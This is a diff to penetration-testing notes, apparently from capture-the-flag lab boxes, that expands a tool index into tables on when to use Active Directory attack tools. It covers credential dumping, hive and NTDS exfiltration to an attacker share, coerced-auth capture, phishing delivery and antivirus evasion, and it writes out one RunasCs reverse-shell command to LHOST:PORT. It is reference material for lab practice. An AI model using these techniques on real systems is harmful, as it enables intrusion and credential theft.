@@ -532,11 +532,67 @@ pdf2john "doc.pdf"         > h ; john h --wordlist=rockyou.txt
 - *Backup Operators* — you don't need =SeBackupPrivilege= enabled in the token;
   =reg.py= does it server-side.
 
-* 21. Tool index
-=nmap=, =rustscan=, =nxc (NetExec)=, =smbclient(.py)=, =feroxbuster=,
-=gobuster=, =ffuf=, =wpscan=, =responder=, =ntlm_theft=, =hashcat=, =john=,
-=impacket= (=GetUserSPNs=, =GetNPUsers=, =secretsdump=, =reg=, =dacledit=,
-=getST=, =smbserver=, =mssqlclient=), =bloodhound-ce.py= / =SOAPHound= /
-=SOAPy=, =bloodyAD=, =certipy-ad=, =evil-winrm=, =RunasCs=, =chisel=,
-=proxychains=, =penelope=, =msfvenom=, =swaks=, =keepass2john=, =pdf2john=,
-=EfsPotato=, =mimikatz=.
+* 21. Tool index — which tool, and when to reach for it
+Every tool used across these boxes, grouped by the moment you need it.
+
+** Recon & enumeration
+| Tool                     | Reach for it when...                                                        |
+|--------------------------+-----------------------------------------------------------------------------|
+| =nmap=                   | full port sweep (=-p-=) then service scan (=-sC -sV=) the open ports        |
+| =rustscan=               | a faster initial sweep; feeds nmap                                          |
+| =nxc= (NetExec)          | the swiss army knife: validate creds, list shares/users, spray — over       |
+|                          | smb/ldap/winrm/mssql/rdp/ssh. =(Pwn3d!)= = admin on that host               |
+| =smbclient= / =.py=      | browse and pull files from a share once nxc shows it readable               |
+| =feroxbuster=/=gobuster= | directory brute on a web server (gobuster's native proxy for tunnels)       |
+| =ffuf=                   | vhost/subdomain fuzzing, and any POST fuzz (login spray, username oracle)   |
+| =wpscan=                 | WordPress plugin + user enumeration                                         |
+
+** AD graph & ACL/CS abuse
+| Tool                        | Reach for it when...                                                     |
+|-----------------------------+--------------------------------------------------------------------------|
+| =bloodhound-ce.py= / nxc    | collect the AD graph when SMB/LDAP are reachable                         |
+| =SOAPHound= / =SOAPy=       | collect + write when ONLY ADWS (9389) is open (445/389 firewalled)       |
+| =bloodyAD=                  | run the ACL abuse: reset pw, add self to a group, WriteOwner chain,      |
+|                             | clear logonHours, restore a deleted account, =get writable= raw DACLs    |
+| =net rpc password=          | reset a password over SMB (GenericAll / ForceChangePassword), no tooling |
+| =certipy-ad=                | find & abuse AD CS (ESC1/3/7); auth the pfx (PKINIT or =-ldap-shell=)     |
+| =dacledit.py=               | write an ACE — e.g. grant yourself DCSync with WriteDacl on the domain   |
+
+** Kerberos, cracking & credential access
+| Tool                   | Reach for it when...                                                          |
+|------------------------+-------------------------------------------------------------------------------|
+| =GetUserSPNs.py=       | kerberoast SPN accounts (fix clock skew first)                                |
+| =GetNPUsers.py=        | AS-REP roast users without preauth                                            |
+| =targetedKerberoast.py=| kerberoast after writing an SPN (you hold GenericWrite)                       |
+| =getST.py=             | S4U / request service tickets (RBCD, impersonation)                           |
+| =secretsdump.py=       | dump SAM/LSA/NTDS — DCSync, local hives, or an offline =ntds.dit=             |
+| =reg.py=               | exfil SAM/SYSTEM hives as Backup Operators (no SeBackup needed in the token)  |
+| =smbserver.py=         | attacker SMB share: receive hives, exfil NTDS, catch coerced auth             |
+| =mimikatz=             | read LSASS for logged-on creds once SYSTEM (mind AMSI/Defender)               |
+| =hashcat= / =john=     | crack offline: TGS/AS-REP/NTLM/NetNTLMv2, KeePass, PDF                        |
+| =keepass2john=/=pdf2john= | turn a .kdbx / .pdf into a crackable hash                                  |
+| =responder=            | capture NetNTLMv2 from coerced auth (=-I tun0=)                               |
+| =ntlm_theft=           | generate the coercion files (.lnk/.scf/...) to drop or upload                 |
+
+** Access, lateral movement & pivoting
+| Tool               | Reach for it when...                                                              |
+|--------------------+-----------------------------------------------------------------------------------|
+| =evil-winrm=       | shell over WinRM; =-H <hash>= for pass-the-hash                                    |
+| =RunasCs=          | run a process/shell as another *local* account whose creds (pw or hash) you hold  |
+|                    | — the runas you can script. Classic use: you have a shell as user A but find a     |
+|                    | local service account B in =C:\Users=; =RunasCs.exe B 'PASS' cmd.exe -r LHOST:PORT= |
+|                    | spawns a reverse shell as B (e.g. to reach B's local Backup Operators membership)  |
+| =chisel=           | pivoting: reverse SOCKS to reach a network you can't touch, or a single            |
+|                    | port-forward to an internal-only service (e.g. an app's web port)                 |
+| =proxychains=      | push a normal tool through the chisel SOCKS proxy                                  |
+| =mssqlclient.py=   | talk to MSSQL (=-windows-auth= for a domain acct): impersonate sa, xp_cmdshell,   |
+|                    | xp_dirtree coerced auth                                                           |
+
+** Payloads, delivery & handlers
+| Tool              | Reach for it when...                                                               |
+|-------------------+------------------------------------------------------------------------------------|
+| =msfvenom=        | generate a payload — incl. meterpreter when you need its features (screenshot, …)  |
+| =nc= / =penelope= | catch reverse shells (penelope auto-upgrades the PTY and handles multiple sessions)|
+| =swaks=           | deliver a phishing mail / attachment through a mail server                         |
+| =EfsPotato=       | =SeImpersonate= → SYSTEM; compile the .cs on-box with =csc.exe= to dodge AV         |
+| Go (=go build=)   | a custom reverse shell that beats signatured payloads under Defender               |
